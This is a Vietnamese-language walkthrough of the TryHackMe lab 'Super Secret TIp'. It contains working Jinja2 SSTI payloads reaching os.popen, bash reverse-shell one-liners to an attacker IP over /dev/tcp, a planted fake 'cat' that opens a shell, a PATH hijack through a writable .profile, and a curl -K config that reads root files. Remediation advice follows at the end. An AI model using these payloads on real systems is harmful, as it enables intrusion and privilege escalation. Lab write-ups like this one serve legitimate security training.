@@ -1,0 +1,229 @@
+---
+title: 'Super Secret TIp'
+description: 'Một LFI bằng null-byte làm lộ source Flask và một mật khẩu debug khôi phục được bằng XOR; bypass X-Forwarded-For chạm tới SSTI để RCE, rồi PATH hijack qua .profile ghi được và một cron root curl -K cho di chuyển ngang và đọc file tùy ý với quyền root.'
+date: 2026-07-31
+platform: tryhackme
+room: 'Super Secret TIp'
+roomUrl: 'https://tryhackme.com/room/supersecrettip'
+difficulty: medium
+tags:
+  - 'web'
+  - 'flask'
+  - 'lfi'
+  - 'ssti'
+  - 'rce'
+  - 'python'
+  - 'scheduled-tasks'
+  - 'privesc'
+  - 'linux'
+  - 'crypto'
+vulnClasses:
+  - 'local file inclusion'
+  - 'server-side template injection'
+  - 'executable path hijacking'
+  - 'cronjob command injection'
+  - 'reversible secret storage'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Super Secret TIp — LFI Null-Byte Tới SSTI, Một PATH Hijack, Và Đọc File Root Qua curl -K**
+
+_Một walkthrough cho phòng "Super Secret TIp" trên TryHackMe. Một endpoint tải xuống chỉ kiểm tra bốn ký tự cuối của tên file bị bypass bằng một null byte để đọc source Flask; source làm lộ một mật khẩu debug "mã hóa" bằng XOR mà ta khôi phục offline; một kiểm tra_ _`X-Forwarded-For`_ _canh cổng một trang debug phản chiếu dữ liệu session qua_ _`render_template_string`_ _(SSTI), cho RCE; rồi một PATH hijack qua_ _`.profile`_ _ghi được đưa ta sang user khác, và một cron root chạy_ _`curl -K`_ _trên một file config user ghi được cho phép đọc file tùy ý với quyền root._
+
+> Flag, mật khẩu khôi phục được, và IP máy tấn công đều được che. Super Secret TIp là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu huấn luyện được phép. Giá trị flag hiển thị dưới dạng `THM{<redacted>}`; plaintext mật khẩu khôi phục được được giữ kín.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`/cloud` chỉ cho tải `.txt` qua kiểm tra `download[-4:] == '.txt'` → một **null byte** bypass nó, cho phép kéo `source.py`, `supersecrettip.txt`, `debugpassword.py`, và `ip.py` → `debugpassword.py` là một **XOR** đơn giản (key `ayham`), nên XOR secret đã lưu sẽ khôi phục **mật khẩu debug** → `/debugresult` dựng trang bằng `render_template_string(template.replace('DEBUG_HERE', debug))` → **SSTI**, nhưng cần `X-Forwarded-For: 127.0.0.1` để qua `ip.checkIP` → Jinja2 SSTI → `subprocess.Popen` RCE → bash reverse shell bọc base64 (`'&;%` bị lọc) → shell với quyền **ayham** (**flag 1**) → một **`~F30s/.profile`** **ghi được** + cron chạy `bash -l` cho `F30s` cho phép **PATH-hijack** **`cat`** → shell với quyền **F30s** → cron của root chạy `curl -K /home/F30s/site_check`, một file config ta sửa được → **đọc** **`/root/flag2.txt`** **với quyền root** → giải mã XOR → **flag 2**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 7.6p1 Ubuntu
+7777/tcp open  http    Werkzeug httpd 2.3.4 (Python 3.11.0)   # "Super Secret TIp"
+```
+
+`gobuster` tìm ra hai route: `/cloud` (trang tải file với ô text 6 ký tự và gợi ý rằng file đáng chú ý bắt đầu bằng `s`) và `/debug` (chạy một lệnh nếu bạn cung cấp đúng mật khẩu).
+
+### **Bước 1 — LFI null-byte: đọc source Flask**
+
+Trình xử lý tải của `/cloud` canh file không phải `.txt` bằng một kiểm tra chuỗi cuối:
+
+```text
+if download[-4:] == '.txt':
+    return send_from_directory(app.root_path, download, as_attachment=True)
+else:
+    return send_from_directory(app.root_path + "/cloud", download, as_attachment=True)
+```
+
+Một **null byte** làm chuỗi kết thúc bằng `.txt` cho phép kiểm tra qua, trong khi filesystem đọc một file khác, nên ta kéo được bất kỳ file nào trong thư mục app. Trước hết lấy source:
+
+```text
+# POST download=source.py   (source.py được phục vụ tường minh)
+```
+
+`source.py` làm lộ ba route (`/cloud`, `/debug`, `/debugresult`), hai import cục bộ (`ip`, `debugpassword`), và việc mật khẩu debug được so sánh với nội dung của `supersecrettip.txt`.
+
+### **Bước 2 — Khôi phục mật khẩu debug (XOR)**
+
+Dùng chiêu null-byte, ta tải `supersecrettip.txt` (secret đã lưu) và `debugpassword.py`, một cipher XOR trần:
+
+```text
+# debugpassword.py
+key = b'ayham'
+def get_encrypted(passwd):
+    return pwn.xor(passwd, key)
+```
+
+App kiểm tra `get_encrypted(user_password) == <supersecrettip.txt>`. Vì XOR đảo ngược được, mật khẩu hợp lệ chỉ là secret đã lưu XOR với key:
+
+```text
+# khôi phục offline:  password = xor(supersecrettip_bytes, b'ayham')
+#  -> <redacted>
+```
+
+### **Bước 3 — Bypass X-Forwarded-For → SSTI → RCE**
+
+Với mật khẩu debug, `/debug` nhận câu lệnh của ta và lưu vào session. Nhưng `/debugresult` trước hết gọi `ip.checkIP(request)` — và `ip.py` (cũng đã tải) cho thấy nó chỉ qua khi `X-Forwarded-For: 127.0.0.1`:
+
+```text
+GET /debugresult
+X-Forwarded-For: 127.0.0.1
+Cookie: session=<từ /debug>
+```
+
+Trình xử lý sau đó làm cái chí mạng — nó ghép giá trị session vào một template và render nó như một chuỗi:
+
+```text
+template = open('./templates/debugresult.html').read()
+return render_template_string(template.replace('DEBUG_HERE', debug), ...)
+```
+
+<Callout type="insight">
+
+`render_template_string` trên nội dung do kẻ tấn công kiểm soát là **server-side template injection**. Jinja2 cho phép ta đi qua đồ thị đối tượng để chạm tới các primitive của OS — con đường kinh điển tới `subprocess.Popen`. Rào chắn duy nhất là một blocklist `'`, `&`, `;`, `%`, ta né bằng base64.
+
+</Callout>
+
+Xác nhận SSTI, rồi chạm tới một trình chạy lệnh qua cây lớp (chỉ số `subprocess.Popen` thay đổi theo mỗi lần boot):
+
+```text
+{{"".__class__.__mro__[1].__subclasses__()}}                       # liệt kê các lớp
+{{"".__class__.__mro__[1].__subclasses__()[415]("id",shell=True,stdout=-1).communicate()}}
+# hoặc, không phụ thuộc chỉ số:
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+```
+
+Vì `&` bị lọc, ta mã hóa base64 bash reverse shell và giải mã phía server:
+
+```text
+echo 'bash -i >& /dev/tcp/$ATTACKER_IP/4444 0>&1' | base64
+# -> gửi dưới dạng: {{ ...Popen("echo <b64> | base64 -d | bash", shell=True, stdout=-1).communicate() }}
+```
+
+Bắt shell với quyền `ayham` (bên trong một container) và lấy flag đầu tiên:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x -> uid=1000(ayham)
+cat /home/ayham/flag1.txt
+# THM{<redacted>}
+```
+
+### **Bước 4 — Di chuyển ngang sang F30s: PATH hijack qua .profile ghi được**
+
+`/etc/crontab` cho thấy hai job liên quan — một của `F30s`, một của `root`:
+
+```text
+*  *  * * *   root    curl -K /home/F30s/site_check
+*  *  * * *   F30s    bash -lc 'cat /home/F30s/health_check'
+```
+
+`.profile` của `F30s` ai cũng ghi được, và `bash -l` source nó như một login shell. Ta đặt một `cat` độc hại trên một PATH ghi được và trỏ PATH của F30s vào đó:
+
+```text
+# /home/ayham/bin/cat
+#!/bin/bash
+bash -i >& /dev/tcp/$ATTACKER_IP/4445 0>&1
+
+echo 'PATH="/home/ayham/bin/:$PATH"' > /home/F30s/.profile
+```
+
+Khi cron của F30s chạy `bash -l ... cat ...`, `cat` giả của ta phát hỏa:
+
+```text
+nc -lvnp 4445
+# connect -> F30s
+```
+
+### **Bước 5 — Đọc file tùy ý với quyền root qua curl -K (flag 2)**
+
+Cron của **root** chạy `curl -K /home/F30s/site_check`. `-K` khiến `curl` đọc các option từ file đó — mà, với quyền `F30s`, ta sở hữu và ghi lại được. `curl` hỗ trợ URL `file://`, nên ta cho root đọc `/root/flag2.txt` và ghi nó ra nơi ta đọc được:
+
+```text
+# /home/F30s/site_check
+url = "file:///root/flag2.txt"
+-o "/home/F30s/flag2.txt"
+```
+
+<Callout type="insight">
+
+`curl -K <file>` biến một file config user ghi được thành một **primitive đọc-và-ghi file tùy ý chạy với quyền root**. Các file gợi ý trên máy ("it's always about root", "the past/back matters") chỉ vào cả việc lạm dụng config `curl` lẫn key XOR cuối cùng.
+
+</Callout>
+
+`flag2.txt` trả về dạng XOR; một lần root đọc thứ hai `/root/secret.txt` cung cấp nguyên liệu key. XOR flag với một key suy ra từ `secret.txt` và `root` (brute-force hai chữ số cuối, lọc theo kết quả có định dạng `THM{<redacted>}` hợp lệ) để khôi phục:
+
+```text
+cat /home/F30s/flag2.txt   # bytes XOR-encoded
+# -> XOR với key khôi phục được -> THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — thực thi mã từ xa và tiết lộ file cấp root (CVSS 3.1 \~9.1,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:L`\*\***).\*\* Một kẻ tấn công không xác thực nối chuỗi:
+
+- một **bypass kiểm tra path bằng null-byte** (LFI) làm lộ source và secret,
+- một **secret XOR đảo ngược được** trả lại mật khẩu debug,
+- một kiểm tra `X-Forwarded-For` **dễ giả mạo**,
+- **SSTI** qua `render_template_string` cho RCE,
+- một **login profile ghi được** cho di chuyển ngang, và
+- một **cron root** **`curl -K`** **trên config user ghi được** cho đọc/ghi file tùy ý với quyền root.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Kiểm tra truy cập file đúng cách** — chuẩn hóa và gò bó đường dẫn, từ chối null byte, và allow-list các file tải được thay vì kiểm tra một chuỗi cuối.
+2. **Đừng tự chế "mã hóa".** XOR với key tĩnh là đảo ngược được; dùng hash mật khẩu thực cho secret và crypto thực cho dữ liệu.
+3. **Đừng tin** **`X-Forwarded-For`** cho phân quyền; lấy IP client chỉ từ proxy tin cậy.
+4. **Không bao giờ render đầu vào không tin cậy như template.** Truyền dữ liệu như biến context; không bao giờ `render_template_string` trên đầu vào người dùng được ghép chuỗi.
+5. **Sửa quyền cron và file.** Đặt `~F30s/.profile` và `site_check` chỉ thuộc sở hữu/ghi được bởi tài khoản tin cậy của chúng, và không bao giờ chạy `curl -K` bằng root trên config user ghi được.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Kiểm tra chuỗi cuối không phải xác thực đường dẫn.** Một null byte đi thẳng qua `download[-4:] == '.txt'`.
+- **Source + crypto yếu = credential miễn phí.** Đọc `debugpassword.py` biến "secret" thành một phép khôi phục XOR một dòng.
+- **`render_template_string`** **trên đầu vào người dùng là SSTI**, và một kiểm tra `X-Forwarded-For` không phải là kiểm soát truy cập.
+- **`curl -K`** **trên một file ghi được là một primitive đọc/ghi file với quyền root** — một con đường leo thang tinh vi nhưng mạnh.
+
+Cảm ơn bạn đã đọc. Super Secret TIp xếp chồng những lỗi nhỏ, thực tế — kiểm tra phần mở rộng cẩu thả, XOR tự chế, một header giả mạo được, một template injectable, một profile lỏng, và một cron nguy hiểm — thành một cuộc xâm nhập từ xa hoàn chỉnh.
